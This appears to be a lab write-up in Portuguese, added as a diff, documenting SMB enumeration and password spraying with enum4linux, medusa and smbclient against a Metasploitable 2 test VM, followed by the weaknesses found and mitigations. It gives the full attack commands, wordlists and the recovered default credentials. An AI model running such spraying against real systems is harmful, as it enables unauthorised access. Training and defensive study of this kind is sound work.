@@ -1,0 +1,93 @@
+# 🖥️ Cenário: Enumeração e Password Spraying em SMB (Metasploitable 2)
+
+# 1. Enumeração de informações SMB
+
+Comando:
+enum4linux -a 192.168.56.101 | tee enum4_output.txt
+
+Explicação:
+enum4linux → ferramenta para enumeração SMB
+-a → executa todas as técnicas de enumeração
+tee → salva a saída em arquivo
+
+Resultado:
+Foi possível coletar informações do sistema, usuários e políticas SMB.
+
+Observação:
+Durante a execução, foi solicitado password, porém foi possível prosseguir mesmo com senha inválida.
+
+---
+
+# 2. Análise dos dados coletados
+
+Comando:
+less enum4_output.txt
+
+Objetivo:
+Analisar usuários válidos e informações úteis para ataque.
+
+---
+
+# 3. Criação de wordlists para password spraying
+
+Usuários:
+echo -e "user\nmsfadmin\nservice" > smb_users.txt
+
+Senhas:
+echo -e "password\n123456\nWelcome123\nmsfadmin" > senhas_spray.txt
+
+---
+
+# 4. Ataque de Password Spraying com Medusa
+
+Comando:
+medusa -h 192.168.56.101 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50
+
+Explicação:
+-h → alvo
+-U → lista de usuários
+-P → lista de senhas
+-M smbnt → módulo SMB (NTLM)
+-t → número de threads por host
+-T → número total de conexões
+
+---
+
+# 5. Resultado do ataque
+
+Credenciais válidas encontradas:
+Usuário: msfadmin
+Senha: msfadmin
+
+---
+
+# 6. Validação de acesso ao serviço SMB
+
+Comando:
+smbclient -L //192.168.56.101 -U msfadmin
+
+Senha utilizada:
+msfadmin
+
+Resultado:
+Acesso às listas de compartilhamento SMB obtido com sucesso.
+
+---
+
+# ⚠️ Vulnerabilidades identificadas
+
+- Enumeração de usuários sem autenticação
+- Aceitação de credenciais fracas
+- Ausência de bloqueio por tentativas
+- Falta de monitoramento de acesso
+
+---
+
+# 🛡️ Mitigações recomendadas
+
+- Implementar política de senhas fortes
+- Configurar bloqueio após múltiplas tentativas de login
+- Desabilitar enumeração anônima (anonymous login)
+- Restringir acesso SMB por IP
+- Ativar logs e monitoramento de autenticação
+- Utilizar autenticação multifator (MFA)
